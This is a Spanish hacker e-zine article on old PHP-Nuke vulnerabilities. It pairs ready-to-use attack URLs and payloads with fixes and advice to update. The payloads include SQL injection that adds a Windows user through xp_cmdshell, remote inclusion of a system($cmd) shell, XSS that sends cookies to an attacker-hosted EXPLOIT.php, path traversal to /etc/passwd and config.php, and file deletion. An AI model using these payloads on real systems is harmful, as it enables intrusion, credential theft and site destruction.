@@ -1,0 +1,478 @@
+JOURNAL: 0ri0n_Team_Venezuela
+TITULO: 4x02: PHP-Nuke: Estudio de Vulnerabilidades • Neperos
+URL: https://www.neperos.com/article/spyj9wbce13adb72
+AUTOR: eZine
+PUBLICADO: 
+
+==============================================================================
+-[ 4x02.txt ]----------------------------------------------------------------
+-[ PHP-Nuke: Estudio de Vulnerabilidades ]--------------[ Mr. kl0nk Manson ]-
+--------------------------------------------------------[ kl0nk@otv.org.ve ]-
+
+
+  Indice General
+
+  [1] Introduccion
+  [2] Yo soy usuario de PHP-Nuke, que hago?
+  [3] Aja, como se si mi sitio es Vulnerable?
+  [4] Listado de Bugs
+    a.- Problemas con los HTTP Referers
+    b.- Ejecucion de comandos
+    c.- Cross Site Scripting
+    d.- Password de usuarios y/o Administrador al Descubierto
+    e.- El famoso ../../
+    f.- Ataques a la Base de Datos
+    g.- Ataque del tipo DoS
+  [5] Conclusiones y Recomendaciones
+  [6] Links
+
+
+  [1] Introduccion
+
+  Este texto esta orientado a todas aquellas personas que tienen instalado
+  como Manejador de Contenido a PHP-Nuke, un Sistema de Portales Web Open
+  Source y basado en PHP y MySQL. Con este paper no quiero que sea estimulo
+  para que personas dedicadas al Web Crackeo se dediquen a hacer daño a
+  sitios basado con PHP-Nuke, ya que hay muchas web's que por una u otra
+  cosa no tienen la posibilidad de estar actualizando sus software cada vez
+  que sale un bug, por lo tanto NO ME HAGO RESPONSABLE por el uso/abuso del
+  material aqui expuesto.
+
+
+  Hago incapie en este Sistema de Portales Web porque soy un usuario /
+  programador del mismo desde sus inicios (version 1.0) y ademas porque
+  ultimamente no ha habido soporte para el mismo y esto trae como
+  consecuencia la NO INFORMACION a sus usuarios; se dice que si eres
+  un User Friendly de algun software debes estar al dia con su problemas,
+  avances, etc. No quiere decir que es el unico o que es el mejor, pero como
+  todo siempre hay fallos que se pueden reparar teniendo un minimo de
+  conociento (para eso es Software Libre).
+
+  Sin mas nada, empecemos ...
+
+
+  [2] Yo soy usuario de PHP-Nuke, que hago?
+
+  Una de mis recomendaciones es la siguiente, subscribirse a la newsletter
+  de PHP-Nuke[1], otra es la subscribicion a boletines de noticias, tales
+  como SecurityFocus[2] (Bugtrack), Nuke Security[3], Kriptopolis[4],
+  HispaSec[5], PHP-Nuke en Español[6], etc.
+
+  Otra es apreder un poco sobre PHP[7], no digo que seas un Wizard en PHP,
+  pero si conocer el manejo del Lenguaje como tambien del MySQL[8], conozco
+  a muchos Webmasters que lo tienen instalado en su Web y no conocen nada de
+  como Programar en PHP/MySQL y por eso muchos sitios han estado OffLine
+  por varios dias y sin saber que ha pasado con el (que lo diga el pana
+  espectr0).
+
+  [3] Aja, como se si mi sitio web es Vulnerable?
+
+  Es muy facil, solo vas a la seccion de _Estaditicas_ de tu sitio
+  (stats.php) y miras que version del PHP-Nuke tienes instalado,
+  luego te vas a el sitio oficial y miras en la seccion de Downloads/Fixe's
+  que de seguro alli habra un parche para tu version (o no es asi NuKeLiTe?).
+  Si tienes alguna version vieja instalada es mejor que te bajes la ultima y
+  actualices tu sitio, claro esta que debes hacer un backup de tu
+  database/sitio primero por si algo te sale mal.
+
+  A continuacion voy a explicar algunos de los Bugs de PHP-Nuke:
+
+
+  a.- Problemas con los HTTP Referers
+
+      Este problema esta en los archivos index.php y categories.php, ya que
+      contienen la funcion getenv(), esta no es mas que una funcion que
+      al pasarle como argumento alguna de las variables HTTP guarda en la
+      base de datos la informacion, en el caso de PHP-Nuke (y PostNuke) la
+      trabajan de la siguiente forma:
+
+      getenv("HTTP_REFERER");
+
+      Actualmente la funcion mysql_query no es vulnerable pero si podria ser
+      la de mssql, esto es porque la UNION no es soportada por el argumento
+      INSERT, aqui les dejo un ejemplo:
+
+      if ($httpref==1) {
+        $referer = getenv("HTTP_REFERER");
+          if (($referer=="") OR ereg("unknown", $referer) OR
+                                eregi($nukeurl,$referer)) {
+
+          } else {
+              sql_query("insert into $prefix"._referer."
+              values (NULL, '$referer')", $dbi);
+            }
+       ...
+
+       Se puede ver si eres vulnerable, siempre y cuando tengas activa la
+       opcion de referer's.
+
+       Por ejemplo, un tipo de ataque podria ser el siguiente:
+
+       GET /category.php HTTP/1.0
+       Host: Victima.com
+       Referer: ('yo-soy-root'); exec master..xp_cmdshell 'net user test
+                testpass /ADD'--
+
+
+       Utilizando para la insercion:
+
+       insert into nuke_referer values (NULL, 'yo-soy-root'); exec
+       master..xp_cmdshell 'net user test testpass /ADD' --')
+
+
+  b.- Ejecucion de comandos
+
+      Esta es porque versiones desde la 5.2 a la 5.4 traian la opcion de que
+      se pudiera incluir archivos formateados en HTML en el index del sitio,
+      esto trajo el problema de que algun _abusador_ se aprobechara de esto
+      creando un archivo X.php y agregandole las siguientes lineas:
+
+      system($cmd);
+
+      NOTA: Donde la funcion system($cmd); ejecutara comandos del sistema
+            operativo.
+
+      Pudieran ejecutar remotamente comandos en el servidor, pudiendose
+      apoderar de algun fichero instalado en el servidor o del archivo
+      config.php, que teniendo a la mano los datos de la database pudiesen
+      conectarse remotamente, modificar la cuenta root del sitio y apoderarse
+      del sitio en casi su totalidad.
+
+      La cuestion es subir el archivo X.php a algun servidor que de soporte
+      a PHP, luego escribir en el URL de cualqiuer Browser:
+
+      http://victima.com/index.php?file=http://servidor_gratis.com/X.php
+
+      Y pasandole como parametros al archivo X.php (por ejemplo &cmd=ls%20-al)
+      obtendrian el listado de los archivos del servidor victima.
+
+      Hay varias soluciones de este problema, las cuales son:
+
+
+      * Editar el archivo php.ini y colocar la opcion
+
+        allow_url_fopen = OFF
+
+        y para ponerlo en modo seguro al PHP, colocar la variable
+
+        safe_mode = On
+
+
+      * Borrar del archivo index.php la siguiente linea:
+
+        if (!@file($file) OR (eregi("../",$file)) OR
+        (eregi("http://",$file))) {
+
+        Ya que solamente bloqueria las entradas http:// pero que pasaria si
+        se intentara con ftp:// ?.
+
+
+  c.- Cross Site Scripting
+
+      De estos sufren muchos modulos/codigos el PHP-Nuke, que apartir de la
+      version 5.3.1 se fueron parcheando, el cual con un navegador que tenga
+      habilitado JavaScript/VBScript mas un codigo malicioso en alguno de
+      estos lenguajes se podian obtener archivos, tantos en el cliente como
+      en el servidor, ademas de poner en descubierto el codigo total del
+      sitio, aqui les dejo unos ejemplos:
+
+      * http://victima.com/friend.php?op=SiteSent&fname=[SCRIPT]
+      * http://victima.com/modules.php?op=modload&name=Web_Links&file=
+        index&l_op=ratelink&lid=126&ttitle=[SCRIPT]
+      * http://victima.com/modules.php?name=Downloads&d_op=viewdownload
+        details&lid=02&ttitle=[SCRIPT]
+      * http://victima.com/modules.php?name=Downloads&d_op=ratedownload&
+        lid=118&ttitle=[SCRIPT]
+      * http://victima.com/modules.php?op=modload&name=Members_List&file
+        =index&letter=[SCRIPT]
+      * http://victima.com/submit.php?subject=[SCRIPT]&story=[SCRIPT]&
+        storyext=[SCRIPT]&op=Preview
+      * http://victima.com/user.php?op=userinfo&uname=[SCRIPT]
+
+      Tambien los ADDONS NO OFICIALES pueden sufrir de bugs, por lo tanto no
+      es recomendable instalarlos nuestro sitio web, por ejemplo, estan estos
+      3 ADDONS (DMOZGateway, IMessenger y XForum):
+
+      * DMOZGateway
+
+       http://victima.com/modules.php?op=modload&name=DMOZGateway&file=index
+       &topic=[SCRIPT]
+
+      * IMessenger
+
+      <script>window.location.href='http://victima.com/im.php?username_to=
+      h4x0r&subject='+document.cookie+'&message=message&action=send';
+      </script>
+
+      * XForum
+
+      http://victima.com/modules.php?op=modload&name=XForum&file=[SCRIPT]&
+      fid=2
+
+
+      Donde [SCRIPT] puede ser <script>alert(document.cookie);</script>
+
+
+      La recomendacion para este tipo de casos es NO INSTALAR modulos NO
+      OFICIALES.
+
+      Estos modulos son vulnerables a estos tipos de ataques, ya que es por
+      la forma de su programacion, si editamos el archivo modules.php
+      (versiones anteriores a la 5.3.1):
+
+      include("modules/$name/$file.php");
+
+      Una forma de reparlo temporalmente esta en remplazar el codigo
+      anterior por las siguientes lineas:
+
+      switch($op) {
+
+          case "modload":
+           if (!isset($mainfile)) { include("mainfile.php"); }
+            if (ereg("\.\.",$name) || ereg("\.\.",$file)) {
+              echo "You are so cool";
+              break;
+              } else {
+                 include("modules/$name/$file.php");
+                }
+                break;
+                default:
+                die ("Sorry, you can't access this file directly...");
+                break;
+
+            }
+
+
+  d.- Password de usuarios y/o Administrador al Descubierto
+
+      Para mi este es uno de los grandes bug que sufria los usuarios/admin
+      de los sitios bajo PHP-Nuke, ya que todos los password quedan en
+      los famosos cookies de forma encripdata Base64, esto es vulnerable,
+      ya que aplicando un ataque del tipo Cross Site Scripting (descrito
+      anteriormente) se puede obtener los cookies del admin/usuarios
+      de manera facil y rapida y mas si eres usuario de versiones
+      anteriores al Internet Explorer 6.01, Mozilla 0.9.8, Opera 0.2 y
+      Konqueror 2.0.1. Si el atacante conoce un poco de programacion
+      y ademas maneja PHP (funciones base64_encode y base64_decode) podria
+      crear facil un fichero .php con las funciones, introduccir el password
+      y decodificarlo, y asi tener el sitio victima en sus manos.
+
+      Aqui hay un ejemplo de un cookie encriptado Base64:
+
+      lang
+      spanish
+      victima.com/
+      0
+      725504896
+      29523774
+      551579360
+      29450340
+      *
+      admin
+      QWRtaW46TmljZV9Ucnk6DQo=
+      victima.com/
+      0
+      1451582336
+      29456384
+      3432929360
+      29450340
+      *
+
+      Donde el password encriptado base64 es el numero 11 de abajo hacia
+      arriba (QWRtaW46TmljZV9Ucnk6DQo=), el cual decodificado significa
+      Nice_Try
+
+      La gente de ISecureLabs[9] ha puesto a su dispocision un archivo que
+      desencripta los ficheros codificado base64 y pueden encontarlos en
+      http://www.isecurelabs.com/base64.php
+
+      La estrategia a utilizar para sacar las contrase§as era la siguiente:
+
+
+      1. Crear un script en PHP que contuviera la funcion
+
+      getenv("QUERY_STRING")
+
+
+      2. Buscar un sitio web que de PHP Gratis y subir el archivo EXPLOIT.php,
+         crear un link con el siguiente codigo:
+
+      <a href="about://victima.com/<script>window.open("http://servidor_gratis.com
+      /EXPLOIT.php?"+document.cookie);</script>">Hey, este es el ultimo exploit
+      remoto para PHP-Nuke!</a>
+
+
+      Estos Bug han sido reparados a partir de la version 5.3.1 y ahora
+      PHP-Nuke en vez de utilizar Base64 utiliza MD5 para codificar las
+      contrase§as en su sistema.
+
+
+  e.- El famoso ../../
+
+      Este bug no es nada mas comocido en los CGI's hechos en Perl sino
+      en PHP, este se da por error del programador del CGI y por lo
+      tanto se puede obtener archivos del sistema donde este instalado
+      el PHP-Nuke, para ello voy a dejar dos ejemplos, uno el de un
+      modulo llamado Gallery Nuke[10] y el otro el del FileManager que venia
+      incluido en las versiones anteriores a la 5.3.1
+
+      * Gallery Nuke
+
+        http://victima.comm/modules.php?set_albumName=album01&id=aaw&op=
+        modload&name=gallery&file=index&include=../../../../../../etc/hosts
+
+
+      * FileManager
+
+        Este hace tiempo era una de los mejores Addons que tenia el PHP-Nuke,
+        ya que no habia necesidad de trabajar con algun cliente FTP o SCP
+        para subir los archivos al servidor. Francisco Burzi decidio
+        eliminar ese modulo (gracias a una encuesta realizada en su sitio
+        web) porque ademas de ser muy buen modulo se prestaba para ser
+        vulnerable a ataques.
+
+        El problema radicaba en los archivos admin.php y case.filemanager.php,
+        donde el al archivo admin.php no habia comprobacion de que el que
+        estaba introduciendo el codigo era administrador del sitio, lo cual
+        traia como consecuencia que cualqueir persona pudiera copiar/borra
+        archivos sin necesidad de ser administrador. Aqui les dejo un ejemplo
+        de cual era la forma de copiar archivos:
+
+        http://victima.comg/admin/case/case.filemanager.php/admin.php?op=move
+        &confirm=1&do=copy&basedir=&file=../../config.php&newfile=config.txt
+
+        Con esto el atacante copiaba el archivo config.php en un nuevo archivo
+        llamado config.txt, asi podia visualizarlo y tomar los datos de la
+        database de manera de luego conectarse a la database de forma remota.
+
+        En el proximo ejemplo esta la forma de borrar el archivo index.php
+        (teniendo permisiologia 666 o 777)
+
+        http://victima.com/admin/case/case.filemanager.php/admin.php?op=del&
+        confirm=1&basedir=&file=index.php
+
+        Este problema fue solucionado cuando salio la version 5.2 del mismo.
+        La solcuion temporal era cambiar las siguientes lineas en el archivo
+        admin.php
+
+        if ($admintest) {
+
+        por
+
+        if ($admintest == 1) {
+
+        o
+
+        if($upload) {
+
+        por
+
+        if(($upload && $admintest) && ($band == "0" && $basedir)) {
+
+
+        No solo PHP-Nuke era vulnerable a este ataque sino a su derivado
+        PostNuke[11] (versiones anteriores a la 0.64)
+
+
+     *  Opendir.php
+
+        Este archivo no comprueba lo que esta insertando en su peticion,
+        en la cual se podia obtener cualquier fichero en el sistema, la
+        sintaxis es la siguiente:
+
+        http://victima.com/opendir.php?requesturl=/etc/passwd
+
+        La solucion es simplemente reescribir el codigo con las siguientes
+        lineas:
+
+        if (!@file($requesturl) OR (eregi("../",$requesturl)) OR (eregi("http://",$requesturl))) {
+
+        O Borrar el archivo opendir.php
+
+
+     * Ataques a la Base de Datos
+
+       Este problema radica en que si el atacante obtiene el UserID y
+       Username era posible entrar al sistema sin contraseña.
+
+       La informacion que necesitaban la sacaban del modulo Members_List.
+       Los archivos vulnerables son el article.php y mainfile.php (PHP-Nuke)
+       y article.php y mainfile2.php (Postnuke). Las versiones afectadas
+       eran las inferiores a la 5.2 (PHP-Nuke) y las 0.62/0.63/0.64 de
+       PostNuke, a continuacion viene el exploit:
+
+       http://victima.com/article.php?save=1&sid=20&[SID]cookieusrtime=
+       160000&[FECHA DE EXPIRACION DEL COOKIE]user=USERID:USERNAME:'
+
+       o
+
+       uname='USERNAME  codificado en base64
+
+
+       La forma de reparlo temporalmente es editar el archivo article.php
+       y cambiarlo por este codigo.
+
+       if (($save) &&  (is_user($user))) {
+          cookiedecode($user);
+          mysql_query("update $pntable[users] set umode='$mode',
+          uorder='$order', thold='$thold' where uid='$cookie[0]'");
+          getusrinfo($user);
+          $info = base64_encode("$userinfo[uid]:$userinfo[uname]:$userinfo[pass]:
+          $userinfo[storynum]:$userinfo[umode]:$userinfo[uorder]:$userinfo[thold]:
+          $userinfo[noscore]");
+          setcookie("user","$info",time()+$cookieusrtime);
+       }
+
+
+     * Ataque del tipo DoS
+
+       Este tipo de ataques es gracias al archivo modules.php, ya que
+       con solo pasarle a la variable $name el argumento ../ rapidamente
+       empezara a consumir recursos. Por ejemplo:
+
+       http://victima.com/modules.php?op=modload&name=../&file=modules
+
+
+  [5] Conclusiones y Recomendaciones
+
+  En conclusion, como diria mi amigo Anonymous
+
+  " Nunca habra un sistema que no sea vulnerable a ataques, y si no es
+    vulnerable entonces es simplemente DIOS "
+
+  Que mayor recomendacion que decirles que siempre esten actualizados, ya
+  que todo el tiempo saldran bugs tras bugs y nunca podremos estar
+  tranquilo.
+
+  Cualquier Sugerencia, Propuesta indecente (Solo Chicas), Etc pues la
+  pueden hacer a mi correo. La basura, el Spam y todo lo demas se lo
+  pueden enviar a bgates@microsoft.net
+
+  Un saludo a mis amigos: NuKeLiTe, Maquiavelo, Electr0, Zorbas, RoMaNsOft,
+  que gracias a ellos yo me decidi a escribir este articulo.
+
+
+  [6] Links
+
+  [1]  http://www.phpnuke.org
+  [2]  http://www.securityfocus.com
+  [3]  http://www.nuke-security.com
+  [4]  http://www.kriptopolis.com
+  [5]  http://www.hispasec.com
+  [6]  http://www.phpnuke-espanol.org
+  [7]  http://www.php.net
+  [8]  http://www.mysql.com
+  [9]  http://www.isecurelabs.com
+  [10] http://www.menalto.com/projects/gallery-nuke/
+  [11] http://www.postnuke.com
+
+  Otros Links Interesantes:
+
+  [*] http://www.projet7.org
+  [*] http://www.nuke-security.com
+  [*] http://www.twlc.net
+  [*] http://www.kuht.it
+  [*] http://www.securiteam.com
+  [*] http://www.sentry-labs.com
+
+<EOF>
